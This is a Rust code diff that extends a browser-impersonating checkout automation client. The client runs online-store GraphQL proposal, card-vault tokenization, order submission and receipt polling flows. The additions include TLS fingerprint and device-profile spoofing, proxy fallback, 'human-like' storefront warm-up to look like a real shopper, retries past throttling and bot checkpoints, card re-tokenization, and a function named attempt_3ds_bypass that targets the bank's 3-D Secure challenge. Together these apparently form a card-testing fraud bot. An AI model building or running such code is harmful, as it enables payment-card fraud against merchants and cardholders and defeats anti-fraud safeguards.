             invalid_input_error("invalid proxy configuration: failed to create wreq proxy")
@@ -5049,10 +6233,28 @@ fn build_impersonated_client_with_config(config: Option<&ProxyConfig>) -> Result
     Ok(builder.build()?)
 }
 
+fn build_impersonated_client_with_config(config: Option<&ProxyConfig>) -> Result<Client> {
+    build_impersonated_client_with_config_for_profile(&DeviceProfile::baseline(), config)
+}
+
 /// Build a browser-impersonating wreq client with manual redirect handling
 /// disabled (used by [`DynamicSession`] and available to free-function callers).
 pub fn build_impersonated_client() -> Result<Client> {
     build_impersonated_client_with_proxy(None)
+}
+
+/// Build a client whose TLS/HTTP2 emulation matches `profile`.
+pub fn build_impersonated_client_with_profile(profile: &DeviceProfile) -> Result<Client> {
+    build_impersonated_client_with_config_for_profile(profile, None)
+}
+
+/// Build a client for `profile` with an optional strict proxy.
+pub fn build_impersonated_client_with_proxy_for_profile(
+    profile: &DeviceProfile,
+    proxy: Option<&str>,
+) -> Result<Client> {
+    let config = ProxyConfig::parse_optional(proxy)?;
+    build_impersonated_client_with_config_for_profile(profile, config.as_ref())
 }
 
 /// Build the same browser-impersonating client with an optional strict proxy.
@@ -5083,6 +6285,10 @@ impl fmt::Debug for DynamicSession {
                 &self.last_checkout_html.is_some(),
             )
             .field("last_card_present", &self.last_card.is_some())
+            .field(
+                "proposal_identity_revealed",
+                &self.proposal_identity_revealed,
+            )
             .field("ctx_present", &true)
             .finish()
     }
@@ -5117,6 +6323,17 @@ fn capture_receipt_action_fields(
         .or_else(|| read("type"));
     captured.action_offer_type = read("offerType");
     captured.action_challenge_type = read("challengeType");
+    captured.action_url = action
+        .get("url")
+        .and_then(json_as_string)
+        .or_else(|| {
+            action.get("offsiteRedirect").and_then(|redirect| {
+                json_as_string(redirect).or_else(|| redirect.get("url").and_then(json_as_string))
+            })
+        })
+        .or_else(|| find_json_string(action, "url"))
+        .map(|url| url.trim().to_string())
+        .filter(|url| url.starts_with("http://") || url.starts_with("https://"));
 }
 
 impl DynamicSession {
@@ -5133,10 +6350,14 @@ impl DynamicSession {
     pub fn new_with_proxy(ctx: FlowContext, proxy: Option<&str>) -> Result<Self> {
         let config = ProxyConfig::parse_optional(proxy)?;
         let proxy_redacted = config.as_ref().map(ProxyConfig::redacted_url);
-        let client = build_impersonated_client_with_config(config.as_ref())?;
+        let client = build_impersonated_client_with_config_for_profile(
+            &ctx.device_profile,
+            config.as_ref(),
+        )?;
         Ok(Self {
             client,
             ctx,
+            proxy_config: config,
             proxy_redacted,
             jar: CapturedCookieJar::new(),
             redirect_history: Vec::new(),
@@ -5146,6 +6367,7 @@ impl DynamicSession {
             attempt_token_generated: false,
             last_checkout_html: None,
             last_card: None,
+            proposal_identity_revealed: false,
         })
     }
 
@@ -5160,6 +6382,56 @@ impl DynamicSession {
     /// Safe redacted proxy label for logs/diagnostics.
     pub fn proxy_redacted(&self) -> Option<&str> {
         self.proxy_redacted.as_deref()
+    }
+
+    pub fn has_proxy(&self) -> bool {
+        self.proxy_config.is_some()
+    }
+
+    /// True only when a real non-placeholder vault session id was captured.
+    pub fn has_valid_vault_session(&self) -> bool {
+        self.captured.vault_session_id_captured && !is_placeholder_value(&self.ctx.vault_session_id)
+    }
+
+    /// Switch this session to a direct client while preserving its cookie jar,
+    /// context/profile, and redirect metadata (old proxy->direct fallback).
+    pub fn switch_to_direct_client_preserving_jar(&mut self) -> Result<()> {
+        let client =
+            build_impersonated_client_with_config_for_profile(&self.ctx.device_profile, None)?;
+        self.client = client;
+        self.proxy_config = None;
+        self.proxy_redacted = None;
+        Ok(())
+    }
+
+    /// POST raw GraphQL JSON with one 429/503 retry honoring Retry-After (<=5s).
+    pub async fn send_gql_with_retry(
+        &mut self,
+        url: &str,
+        headers: HeaderMap,
+        body: Vec<u8>,
+    ) -> Result<CapturedResponse> {
+        let parsed = Url::parse(url)?;
+        let response = self
+            .send_with_redirects(
+                Method::POST,
+                parsed.clone(),
+                headers.clone(),
+                Some(body.clone()),
+            )
+            .await?;
+        if matches!(
+            response.status,
+            StatusCode::TOO_MANY_REQUESTS | StatusCode::SERVICE_UNAVAILABLE
+        ) {
+            let retry_after = header_value(&response.headers, "retry-after").map(str::to_string);
+            let delay = gql_retry_delay_ms(retry_after.as_deref());
+            tokio::time::sleep(Duration::from_millis(delay)).await;
+            return self
+                .send_with_redirects(Method::POST, parsed, headers, Some(body))
+                .await;
+        }
+        Ok(response)
     }
 
     pub fn ctx(&self) -> &FlowContext {
@@ -5190,7 +6462,12 @@ impl DynamicSession {
     /// captured cookies/tokens are preserved; subsequent request builders use
     /// the new profile headers.
     pub fn apply_device_profile(&mut self, profile: DeviceProfile) -> Result<()> {
-        self.ctx.apply_device_profile(profile)
+        self.ctx.apply_device_profile(profile)?;
+        self.client = build_impersonated_client_with_config_for_profile(
+            &self.ctx.device_profile,
+            self.proxy_config.as_ref(),
+        )?;
+        Ok(())
     }
 
     /// Build a session with a validated non-default device profile.
@@ -5372,6 +6649,9 @@ impl DynamicSession {
         }
         if let Some(value) = header_value(headers, "x-checkout-web-source-token") {
             self.captured.source_token = Some(value.to_string());
+            if !is_placeholder_value(value) {
+                self.ctx.source_token = value.to_string();
+            }
         }
         summary.location = header_value(headers, "location").map(str::to_string);
         summary
@@ -5428,6 +6708,7 @@ impl DynamicSession {
             }
         }
         self.captured.checkout_url = Some(url.to_string());
+        self.ctx.checkout_final_url = url.to_string();
     }
 
     /// Capture tokens/URLs/currency from checkout HTML or embedded JSON text.
@@ -5450,6 +6731,9 @@ impl DynamicSession {
             extract_meta_content(text, &["serialized-sourceToken", "serialized-source-token"])
         {
             if !value.trim().is_empty() {
+                if !is_placeholder_value(&value) {
+                    self.ctx.source_token = value.clone();
+                }
                 self.captured.source_token = Some(value);
             }
         }
@@ -5521,6 +6805,9 @@ impl DynamicSession {
                     "data-source-token",
                 ],
             ) {
+                if !is_placeholder_value(&value) {
+                    self.ctx.source_token = value.clone();
+                }
                 self.captured.source_token = Some(value);
             }
         }
@@ -5627,6 +6914,9 @@ impl DynamicSession {
                 self.ctx.currency = value.to_ascii_uppercase();
             }
         }
+        if let Some(taxes_included) = taxes_included_from_checkout_html(text) {
+            self.ctx.taxes_included = taxes_included;
+        }
         if let Some(flex_id) = capture_payment_flexibility_terms_id_from_text(text) {
             self.ctx.payment_flexibility_terms_id = Some(flex_id.clone());
             self.captured.payment_flexibility_terms_id = Some(flex_id);
@@ -5673,11 +6963,7 @@ impl DynamicSession {
         {
             self.ctx.delivery_handle = handle;
         }
-        if let Some(tax_amount) = seller
-            .get("tax")
-            .and_then(|tax| tax.get("totalTaxAmount"))
-            .and_then(extract_money_amount)
-        {
+        if let Some(tax_amount) = seller_block_tax_amount(seller) {
             self.ctx.tax_amount = tax_amount;
         }
         if let Some(shipping_amount) = seller
@@ -5700,18 +6986,22 @@ impl DynamicSession {
         {
             self.ctx.shipping_amount = shipping_amount;
         }
-        if let Some(total) = seller
-            .get("total")
-            .or_else(|| seller.get("checkoutTotal"))
-            .or_else(|| seller.get("runningTotal"))
-            .and_then(extract_money_amount)
-        {
-            if total
-                .parse::<f64>()
-                .map(|value| value > 0.0)
-                .unwrap_or(false)
-            {
-                self.ctx.total_amount = total;
+        for key in [
+            "checkoutTotal",
+            "runningTotal",
+            "totalPrice",
+            "total",
+            "totalAmount",
+        ] {
+            if let Some(total) = seller.get(key).and_then(extract_money_amount) {
+                if total
+                    .parse::<f64>()
+                    .map(|value| value > 0.0)
+                    .unwrap_or(false)
+                {
+                    self.ctx.total_amount = total;
+                    break;
+                }
             }
         }
         if let Some(identifier) = pick_payment_method_identifier(seller) {
@@ -5776,6 +7066,24 @@ impl DynamicSession {
             .as_deref()
             .map(|token| self.apply_session_token(token))
             .unwrap_or(false)
+    }
+
+    /// Re-vault the last card before a submit retry. Never allows the next
+    /// submit when tokenization did not produce a real vault session id.
+    async fn retokenize_card_for_submit(&mut self) -> Result<()> {
+        let Some(card) = self.last_card.clone() else {
+            return Err(invalid_input_error("site error: vault missing card"));
+        };
+        let _ = self.pci_sessions_tokenize(&card).await;
+        if !self.has_valid_vault_session() {
+            let detail = self
+                .captured
+                .pci_sessions_error
+                .clone()
+                .unwrap_or_else(|| "missing_id".to_string());
+            return Err(invalid_input_error(format!("site error: vault {detail}")));
+        }
+        Ok(())
     }
 
     fn capture_recovery_fields_from_response(&mut self, value: &Value) {
@@ -5847,6 +7155,9 @@ impl DynamicSession {
             }
             SubmitRecoveryAction::RetokenizeCard => {
                 self.capture_recovery_fields_from_response(response);
+                // Force the next submit attempt to acquire a fresh vault id.
+                self.ctx.vault_session_id.clear();
+                self.captured.vault_session_id_captured = false;
             }
             SubmitRecoveryAction::None | SubmitRecoveryAction::Fail => {}
         }
@@ -5960,6 +7271,7 @@ impl DynamicSession {
         self.captured.action_type = None;
         self.captured.action_offer_type = None;
         self.captured.action_challenge_type = None;
+        self.captured.action_url = None;
         let submit = value
             .pointer("/data/submitForCompletion")
             .or_else(|| find_json_value(value, "submitForCompletion"))
@@ -6012,6 +7324,7 @@ impl DynamicSession {
         self.captured.action_type = None;
         self.captured.action_offer_type = None;
         self.captured.action_challenge_type = None;
+        self.captured.action_url = None;
         self.captured.poll_graphql_error_code = None;
         self.captured.has_offsite_payment_method = None;
         self.captured.recovery_action = Value::Null;
@@ -6303,6 +7616,72 @@ impl DynamicSession {
         .await
     }
 
+    /// Load one storefront navigation document on this session's client/jar.
+    /// Bounded to 4s; failures return Ok(false) and never abort the card.
+    pub async fn storefront_warmup_document(
+        &mut self,
+        url: &str,
+        referer: Option<&str>,
+    ) -> Result<bool> {
+        let (url, headers) = match storefront_warmup_request_parts(&self.ctx, url, referer) {
+            Ok(parts) => parts,
+            Err(_) => return Ok(false),
+        };
+        let Ok(parsed) = Url::parse(&url) else {
+            return Ok(false);
+        };
+        match tokio::time::timeout(
+            Duration::from_secs(4),
+            self.send_with_redirects(Method::GET, parsed, headers, None),
+        )
+        .await
+        {
+            Ok(Ok(response)) => Ok(response.status.as_u16() < 400),
+            _ => Ok(false),
+        }
+    }
+
+    /// Storefront `/` then product-page warm-up on the same session jar with
+    /// human-like dwell. Failures are ignored.
+    pub async fn run_storefront_warmup(&mut self) -> bool {
+        if !storefront_warmup_enabled() {
+            return false;
+        }
+        let plan = storefront_warmup_plan(&self.ctx);
+        let mut home_ok = false;
+        if let Some((home_url, home_referer)) = plan.first() {
+            home_ok = self
+                .storefront_warmup_document(home_url, home_referer.as_deref())
+                .await
+                .unwrap_or(false);
+            if home_ok {
+                tokio::time::sleep(Duration::from_millis(human_dwell_ms(
+                    150,
+                    180,
+                    next_attempt_seed(),
+                )))
+                .await;
+            }
+        }
+        if home_ok {
+            if let Some((product_url, product_referer)) = plan.get(1) {
+                if self
+                    .storefront_warmup_document(product_url, product_referer.as_deref())
+                    .await
+                    .unwrap_or(false)
+                {
+                    tokio::time::sleep(Duration::from_millis(human_dwell_ms(
+                        150,
+                        200,
+                        next_attempt_seed(),
+                    )))
+                    .await;
+                }
+            }
+        }
+        home_ok
+    }
+
     pub async fn cart_page_document(&mut self) -> Result<CapturedResponse> {
         let (url, headers) = cart_page_request_parts(&self.ctx)?;
         self.send_with_redirects(Method::GET, Url::parse(&url)?, headers, None)
@@ -6310,10 +7689,22 @@ impl DynamicSession {
     }
 
     pub async fn checkout_open_post_cart(&mut self) -> Result<CapturedResponse> {
-        let (url, headers, body) = checkout_open_request_parts(&self.ctx)?;
-        let (response, text) = self
-            .send_for_text(Method::POST, Url::parse(&url)?, headers, Some(body))
-            .await?;
+        let (url, headers, body) = checkout_open_old_request_parts(&self.ctx)?;
+        let result = self
+            .send_for_text(Method::POST, Url::parse(&url)?, headers.clone(), None)
+            .await;
+        let (response, text) = match result {
+            Ok(value) => value,
+            Err(err)
+                if self.has_proxy() && self.switch_to_direct_client_preserving_jar().is_ok() =>
+            {
+                self.send_for_text(Method::POST, Url::parse(&url)?, headers, None)
+                    .await
+                    .map_err(|_| err)?
+            }
+            Err(err) => return Err(err),
+        };
+        let _ = body;
         if !text.is_empty() {
             self.last_checkout_html = Some(text.clone());
             self.capture_checkout_html(&text);
@@ -6499,9 +7890,17 @@ impl DynamicSession {
     /// Full-query ap.py shipping Proposal call with header/JSON capture.
     pub async fn proposal_ap_shipping(&mut self) -> Result<CapturedResponse> {
         let (url, headers, body) = proposal_ap_shipping_request_parts(&self.ctx)?;
-        let response = self
-            .send_with_redirects(Method::POST, Url::parse(&url)?, headers, Some(body))
-            .await?;
+        let response = self.send_gql_with_retry(&url, headers, body).await?;
+        if let Ok(json) = response.json() {
+            self.capture_proposal_json(&json);
+        }
+        Ok(response)
+    }
+
+    /// Cold/minimal first shipping Proposal call with header/JSON capture.
+    pub async fn proposal_ap_shipping_cold(&mut self) -> Result<CapturedResponse> {
+        let (url, headers, body) = proposal_ap_shipping_cold_request_parts(&self.ctx)?;
+        let response = self.send_gql_with_retry(&url, headers, body).await?;
         if let Ok(json) = response.json() {
             self.capture_proposal_json(&json);
         }
@@ -6511,67 +7910,178 @@ impl DynamicSession {
     /// Full-query ap.py delivery Proposal call with header/JSON capture.
     pub async fn proposal_ap_delivery(&mut self) -> Result<CapturedResponse> {
         let (url, headers, body) = proposal_ap_delivery_request_parts(&self.ctx)?;
-        let response = self
-            .send_with_redirects(Method::POST, Url::parse(&url)?, headers, Some(body))
-            .await?;
+        let response = self.send_gql_with_retry(&url, headers, body).await?;
         if let Ok(json) = response.json() {
             self.capture_proposal_json(&json);
         }
         Ok(response)
     }
 
-    /// Run the ap.py shipping then delivery Proposal sequence and report safe
-    /// capture diagnostics. Handles currency negotiation fixes, stale delivery
-    /// re-proposals, and session-token refresh within the 3-attempt cap.
+    /// Run the full-query shipping then delivery Proposal sequence and report
+    /// safe capture diagnostics. The first shipping Proposal is cold/minimal;
+    /// identity is revealed immediately after its response. Handles currency
+    /// (untried), delivery, pending-terms, tax, throttle, session-token
+    /// recovery and one full-identity fallback within 3+1 attempts / 12s wait.
     pub async fn run_ap_proposal_flow(&mut self) -> Result<ApProposalFlowReport> {
         let mut report = ApProposalFlowReport::default();
-        for attempt in 0..MAX_AP_PROPOSAL_ATTEMPTS {
-            if !ap_proposal_attempt_allowed(attempt) {
-                break;
-            }
+        let mut attempts_allowed = MAX_AP_PROPOSAL_ATTEMPTS;
+        let mut identity_fallback_done = false;
+        let mut wait_used_ms = 0u64;
+        let mut first_proposal_gap_done = self.proposal_identity_revealed;
+        let mut attempt = 0usize;
+        while attempt < attempts_allowed {
+            attempt += 1;
             report.shipping_result_type = None;
             report.delivery_result_type = None;
             report.last_error_code = None;
-            let shipping = self.proposal_ap_shipping().await?;
+            let used_cold = !self.proposal_identity_revealed;
+            if !first_proposal_gap_done {
+                tokio::time::sleep(Duration::from_millis(human_dwell_ms(
+                    PRE_PROPOSAL_GAP_BASE_MS,
+                    PRE_PROPOSAL_GAP_SPAN_MS,
+                    next_attempt_seed(),
+                )))
+                .await;
+                first_proposal_gap_done = true;
+            }
+            let shipping = if used_cold {
+                self.proposal_ap_shipping_cold().await?
+            } else {
+                self.proposal_ap_shipping().await?
+            };
+            // Reveal immediately after the first shipping Proposal response.
+            self.proposal_identity_revealed = true;
             let shipping_json = shipping.json().ok();
             report.shipping_result_type =
                 shipping_json.as_ref().and_then(ap_proposal_result_typename);
+            let mut continue_loop = false;
+            let mut break_loop = false;
             if let Some(json) = &shipping_json {
-                let codes = extract_negotiation_error_codes(json);
-                report.last_error_code = codes.first().cloned();
-                match classify_ap_proposal_recovery(&codes) {
-                    ApProposalRecoveryAction::None => {}
-                    ApProposalRecoveryAction::FixCurrency
-                    | ApProposalRecoveryAction::ReproposeDelivery => {
-                        if !apply_ap_negotiation_fix(&mut self.ctx, json) {
-                            break;
-                        }
-                        if attempt + 1 < MAX_AP_PROPOSAL_ATTEMPTS {
-                            continue;
-                        }
-                        break;
-                    }
-                    ApProposalRecoveryAction::RefreshToken => {
-                        let _ = self.refresh_session_token_from_response_or_source(json);
-                        if attempt + 1 < MAX_AP_PROPOSAL_ATTEMPTS {
-                            continue;
-                        }
-                        break;
-                    }
-                    ApProposalRecoveryAction::Fail => break,
+                if let Some(tax_amount) = extract_seller_tax_amount(json) {
+                    self.ctx.tax_amount = tax_amount;
                 }
+                match report.shipping_result_type.as_deref() {
+                    Some("CheckpointDenied") => {
+                        report.last_error_code = Some("CHECKPOINT_REQUIRED".to_string());
+                        break_loop = true;
+                    }
+                    Some("Throttled") => {
+                        let wait_ms = extract_proposal_throttle_delay_ms(json);
+                        if wait_used_ms.saturating_add(wait_ms) <= AP_PROPOSAL_WAIT_BUDGET_MS
+                            && attempt < attempts_allowed
+                        {
+                            wait_used_ms += wait_ms;
+                            tokio::time::sleep(Duration::from_millis(wait_ms)).await;
+                            continue_loop = true;
+                        } else {
+                            report.last_error_code = Some("THROTTLED".to_string());
+                            break_loop = true;
+                        }
+                    }
+                    _ => {
+                        let codes = extract_negotiation_error_codes(json);
+                        report.last_error_code = codes.first().cloned();
+                        let action = classify_ap_proposal_recovery(&codes);
+                        if action != ApProposalRecoveryAction::None {
+                            let applied = match action {
+                                ApProposalRecoveryAction::FixCurrency
+                                | ApProposalRecoveryAction::ReproposeDelivery
+                                | ApProposalRecoveryAction::RefreshTaxes
+                                | ApProposalRecoveryAction::WaitPendingTerms => {
+                                    apply_ap_negotiation_fix(&mut self.ctx, json)
+                                }
+                                ApProposalRecoveryAction::RefreshToken => {
+                                    self.refresh_session_token_from_response_or_source(json)
+                                }
+                                ApProposalRecoveryAction::None | ApProposalRecoveryAction::Fail => {
+                                    false
+                                }
+                            };
+                            if action == ApProposalRecoveryAction::RefreshTaxes {
+                                if let Some(tax_amount) = extract_seller_tax_amount(json) {
+                                    self.ctx.tax_amount = tax_amount;
+                                }
+                            }
+                            if action == ApProposalRecoveryAction::Fail {
+                                let bot_or_stock = codes.iter().any(|code| {
+                                    matches!(
+                                        code.as_str(),
+                                        "CAPTCHA_REQUIRED"
+                                            | "CAPTCHA_METADATA_MISSING"
+                                            | "CHECKPOINT_REQUIRED"
+                                            | "BOT_PROTECTION"
+                                            | "MERCHANDISE_OUT_OF_STOCK"
+                                            | "MERCHANDISE_NOT_ENOUGH_STOCK_AVAILABLE"
+                                    )
+                                });
+                                if used_cold
+                                    && attempt == 1
+                                    && !identity_fallback_done
+                                    && !bot_or_stock
+                                {
+                                    identity_fallback_done = true;
+                                    attempts_allowed += 1;
+                                    continue_loop = true;
+                                } else {
+                                    break_loop = true;
+                                }
+                            } else {
+                                let wait_ms =
+                                    if action == ApProposalRecoveryAction::WaitPendingTerms {
+                                        extract_proposal_poll_delay_ms(json)
+                                    } else {
+                                        AP_PROPOSAL_DEFAULT_RETRY_MS
+                                    };
+                                let can_wait = wait_used_ms.saturating_add(wait_ms)
+                                    <= AP_PROPOSAL_WAIT_BUDGET_MS
+                                    && attempt < attempts_allowed;
+                                if applied && can_wait {
+                                    wait_used_ms += wait_ms;
+                                    tokio::time::sleep(Duration::from_millis(wait_ms)).await;
+                                    continue_loop = true;
+                                } else if applied && has_seller_proposal(json) {
+                                    // Budgets spent: continue with freshest proposal values.
+                                    report.last_error_code = None;
+                                } else if used_cold && !identity_fallback_done && attempt == 1 {
+                                    identity_fallback_done = true;
+                                    attempts_allowed += 1;
+                                    continue_loop = true;
+                                } else {
+                                    break_loop = true;
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+            if continue_loop {
+                continue;
+            }
+            if break_loop {
+                break;
             }
             let has_seller = shipping_json
                 .as_ref()
-                .and_then(|value| find_json_value(value, "sellerProposal"))
-                .is_some();
-            let proceed = matches!(
+                .map(has_seller_proposal)
+                .unwrap_or(false);
+            let result_ok = matches!(
                 report.shipping_result_type.as_deref(),
                 Some("NegotiationResultAvailable")
             ) || (report.shipping_result_type.is_none() && has_seller);
-            if !proceed {
+            let missing_strategy =
+                self.ctx.requires_shipping && is_placeholder_value(&self.ctx.delivery_handle);
+            if used_cold
+                && (!(result_ok && has_seller) || missing_strategy)
+                && !identity_fallback_done
+            {
+                identity_fallback_done = true;
+                attempts_allowed += 1;
+                continue;
+            }
+            if !(result_ok && has_seller) {
                 break;
             }
+
             let delivery = self.proposal_ap_delivery().await?;
             let delivery_json = delivery.json().ok();
             report.delivery_result_type =
@@ -6579,28 +8089,70 @@ impl DynamicSession {
             let Some(json) = delivery_json.as_ref() else {
                 break;
             };
+            if let Some(tax_amount) = extract_seller_tax_amount(json) {
+                self.ctx.tax_amount = tax_amount;
+            }
+            match report.delivery_result_type.as_deref() {
+                Some("CheckpointDenied") => {
+                    report.last_error_code = Some("CHECKPOINT_REQUIRED".to_string());
+                    break;
+                }
+                Some("Throttled") => {
+                    let wait_ms = extract_proposal_throttle_delay_ms(json);
+                    if wait_used_ms.saturating_add(wait_ms) <= AP_PROPOSAL_WAIT_BUDGET_MS
+                        && attempt < attempts_allowed
+                    {
+                        wait_used_ms += wait_ms;
+                        tokio::time::sleep(Duration::from_millis(wait_ms)).await;
+                        continue;
+                    }
+                    report.last_error_code = Some("THROTTLED".to_string());
+                    break;
+                }
+                _ => {}
+            }
             let codes = extract_negotiation_error_codes(json);
             report.last_error_code = codes.first().cloned();
-            match classify_ap_proposal_recovery(&codes) {
+            let action = classify_ap_proposal_recovery(&codes);
+            match action {
                 ApProposalRecoveryAction::None => break,
-                ApProposalRecoveryAction::FixCurrency
-                | ApProposalRecoveryAction::ReproposeDelivery => {
-                    if !apply_ap_negotiation_fix(&mut self.ctx, json) {
-                        break;
-                    }
-                    if attempt + 1 < MAX_AP_PROPOSAL_ATTEMPTS {
-                        continue;
-                    }
-                    break;
-                }
-                ApProposalRecoveryAction::RefreshToken => {
-                    let _ = self.refresh_session_token_from_response_or_source(json);
-                    if attempt + 1 < MAX_AP_PROPOSAL_ATTEMPTS {
-                        continue;
-                    }
-                    break;
-                }
                 ApProposalRecoveryAction::Fail => break,
+                _ => {
+                    let applied = match action {
+                        ApProposalRecoveryAction::FixCurrency
+                        | ApProposalRecoveryAction::ReproposeDelivery
+                        | ApProposalRecoveryAction::RefreshTaxes
+                        | ApProposalRecoveryAction::WaitPendingTerms => {
+                            apply_ap_negotiation_fix(&mut self.ctx, json)
+                        }
+                        ApProposalRecoveryAction::RefreshToken => {
+                            self.refresh_session_token_from_response_or_source(json)
+                        }
+                        ApProposalRecoveryAction::None | ApProposalRecoveryAction::Fail => false,
+                    };
+                    if action == ApProposalRecoveryAction::RefreshTaxes {
+                        if let Some(tax_amount) = extract_seller_tax_amount(json) {
+                            self.ctx.tax_amount = tax_amount;
+                        }
+                    }
+                    let wait_ms = if action == ApProposalRecoveryAction::WaitPendingTerms {
+                        extract_proposal_poll_delay_ms(json)
+                    } else {
+                        AP_PROPOSAL_DEFAULT_RETRY_MS
+                    };
+                    let can_wait = wait_used_ms.saturating_add(wait_ms)
+                        <= AP_PROPOSAL_WAIT_BUDGET_MS
+                        && attempt < attempts_allowed;
+                    if applied && can_wait {
+                        wait_used_ms += wait_ms;
+                        tokio::time::sleep(Duration::from_millis(wait_ms)).await;
+                        continue;
+                    }
+                    if applied && has_seller_proposal(json) {
+                        report.last_error_code = None;
+                    }
+                    break;
+                }
             }
         }
         report.checkpoint_data_captured = self.captured.checkpoint_data.is_some();
@@ -6631,8 +8183,11 @@ impl DynamicSession {
             .await
     }
 
-    pub async fn pci_sessions_tokenize(&mut self, card: &CardInput) -> Result<CapturedResponse> {
-        self.last_card = Some(card.clone());
+    async fn pci_sessions_tokenize_once(
+        &mut self,
+        card: &CardInput,
+        timeout: Duration,
+    ) -> Result<CapturedResponse> {
         let scope = self.resolved_payment_session_scope();
         let (default_url, headers, body) =
             pci_sessions_request_parts_with_scope(&self.ctx, card, &scope)?;
@@ -6641,12 +8196,37 @@ impl DynamicSession {
             .pci_sessions_url
             .clone()
             .unwrap_or(default_url);
-        let response = self
-            .send_with_redirects(Method::POST, Url::parse(&url)?, headers, Some(body))
-            .await?;
+        let response = match tokio::time::timeout(
+            timeout,
+            self.send_with_redirects(Method::POST, Url::parse(&url)?, headers, Some(body)),
+        )
+        .await
+        {
+            Ok(Ok(response)) => response,
+            Ok(Err(_)) => {
+                self.captured.pci_sessions_error = Some("request_failed".to_string());
+                self.captured.vault_session_id_captured = false;
+                self.ctx.vault_session_id.clear();
+                return Err(invalid_input_error("PCI session request failed"));
+            }
+            Err(_) => {
+                self.captured.pci_sessions_error = Some("timeout".to_string());
+                self.captured.vault_session_id_captured = false;
+                self.ctx.vault_session_id.clear();
+                return Err(invalid_input_error("PCI session request timed out"));
+            }
+        };
+        if !response.status.is_success() {
+            self.captured.pci_sessions_error = Some(format!("http_{}", response.status.as_u16()));
+            self.captured.vault_session_id_captured = false;
+            self.ctx.vault_session_id.clear();
+            return Ok(response);
+        }
         match response.json() {
             Ok(json) => {
                 if !self.capture_pci_sessions_json(&json) {
+                    self.captured.vault_session_id_captured = false;
+                    self.ctx.vault_session_id.clear();
                     let detail = self
                         .captured
                         .pci_sessions_error
@@ -6657,7 +8237,44 @@ impl DynamicSession {
             }
             Err(_) => {
                 self.captured.pci_sessions_error = Some("invalid_json".to_string());
+                self.captured.vault_session_id_captured = false;
+                self.ctx.vault_session_id.clear();
                 eprintln!("pci_sessions_tokenize: response was not valid JSON (invalid_json)");
+            }
+        }
+        Ok(response)
+    }
+
+    pub async fn pci_sessions_tokenize(&mut self, card: &CardInput) -> Result<CapturedResponse> {
+        self.last_card = Some(card.clone());
+        let had_proxy = self.has_proxy();
+        let response = self
+            .pci_sessions_tokenize_once(card, Duration::from_secs(if had_proxy { 4 } else { 6 }))
+            .await?;
+        if self.has_valid_vault_session() {
+            return Ok(response);
+        }
+        let should_fallback = should_pci_direct_fallback(
+            had_proxy && self.has_proxy(),
+            self.has_valid_vault_session(),
+        );
+        if should_fallback {
+            if let Ok(mut direct) = DynamicSession::new_with_proxy(self.ctx.clone(), None) {
+                direct.captured.pci_sessions_url = self.captured.pci_sessions_url.clone();
+                if let Ok(direct_response) = direct
+                    .pci_sessions_tokenize_once(card, Duration::from_secs(6))
+                    .await
+                {
+                    if direct.has_valid_vault_session() {
+                        self.ctx.vault_session_id = direct.ctx.vault_session_id.clone();
+                        self.captured.vault_session_id_captured = true;
+                        self.captured.pci_sessions_error = None;
+                        return Ok(direct_response);
+                    }
+                    if let Some(error) = direct.captured.pci_sessions_error.clone() {
+                        self.captured.pci_sessions_error = Some(error);
+                    }
+                }
             }
         }
         Ok(response)
@@ -6715,9 +8332,7 @@ impl DynamicSession {
             self.generate_attempt_token();
         }
         let (url, headers, body) = submit_ap_flow_request_parts(&self.ctx)?;
-        let response = self
-            .send_with_redirects(Method::POST, Url::parse(&url)?, headers, Some(body))
-            .await?;
+        let response = self.send_gql_with_retry(&url, headers, body).await?;
         if let Ok(json) = response.json() {
             self.capture_submit_json(&json);
         }
@@ -6735,11 +8350,61 @@ impl DynamicSession {
         drive_submit_recovery(&mut transport, MAX_SUBMIT_RECOVERY_ATTEMPTS).await
     }
 
+    /// Fetch the bank offsite 3DS challenge URL using this session's client
+    /// (same TLS/profile/cookies/proxy), bounded to 10 seconds.
+    pub async fn attempt_3ds_bypass(&mut self, offsite_url: &str) -> ThreeDsBypassOutcome {
+        let trimmed = offsite_url.trim();
+        if !(trimmed.starts_with("http://") || trimmed.starts_with("https://")) {
+            return ThreeDsBypassOutcome::Error;
+        }
+        let Ok(parsed) = Url::parse(trimmed) else {
+            return ThreeDsBypassOutcome::Error;
+        };
+        let mut headers = HeaderMap::new();
+        if browser_base_headers(
+            &mut headers,
+            &self.ctx,
+            &self.ctx.device_profile.accept_language,
+        )
+        .is_err()
+        {
+            return ThreeDsBypassOutcome::Error;
+        }
+        for (name, value) in [
+            (
+                "accept",
+                "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+            ),
+            ("upgrade-insecure-requests", "1"),
+            ("sec-fetch-dest", "document"),
+            ("sec-fetch-mode", "navigate"),
+            ("sec-fetch-site", "cross-site"),
+            ("sec-fetch-user", "?1"),
+        ] {
+            if set_header(&mut headers, name, value).is_err() {
+                return ThreeDsBypassOutcome::Error;
+            }
+        }
+        let response = match tokio::time::timeout(
+            Duration::from_secs(10),
+            self.send_with_redirects(Method::GET, parsed, headers, None),
+        )
+        .await
+        {
+            Ok(Ok(response)) => response,
+            _ => return ThreeDsBypassOutcome::Error,
+        };
+        let content_type = header_value(&response.headers, "content-type").map(str::to_string);
+        classify_3ds_bypass_response(
+            response.status.as_u16(),
+            content_type.as_deref(),
+            &response.text(),
+        )
+    }
+
     pub async fn poll_for_receipt(&mut self) -> Result<CapturedResponse> {
-        let (url, headers, body) = poll_request_parts(&self.ctx)?;
-        let response = self
-            .send_with_redirects(Method::POST, Url::parse(&url)?, headers, Some(body))
-            .await?;
+        let (url, headers, body) = poll_ap_request_parts(&self.ctx)?;
+        let response = self.send_gql_with_retry(&url, headers, body).await?;
         match response.json() {
             Ok(json) => {
                 self.capture_poll_json(&json);
@@ -6752,6 +8417,7 @@ impl DynamicSession {
                 self.captured.action_type = None;
                 self.captured.action_offer_type = None;
                 self.captured.action_challenge_type = None;
+                self.captured.action_url = None;
                 self.captured.poll_graphql_error_code = Some("invalid_json".to_string());
                 self.captured.has_offsite_payment_method = None;
                 self.captured.recovery_action = Value::Null;
@@ -6873,14 +8539,12 @@ impl SubmitRecoveryTransport for SessionSubmitRecoveryTransport<'_> {
             }
             if self.pending_retokenize {
                 self.pending_retokenize = false;
-                if let Some(card) = self.session.last_card.clone() {
-                    let _ = self.session.pci_sessions_tokenize(&card).await;
-                }
+                self.session.retokenize_card_for_submit().await?;
             }
             let (url, headers, body) = submit_ap_flow_request_parts(&self.session.ctx)?;
             let response = self
                 .session
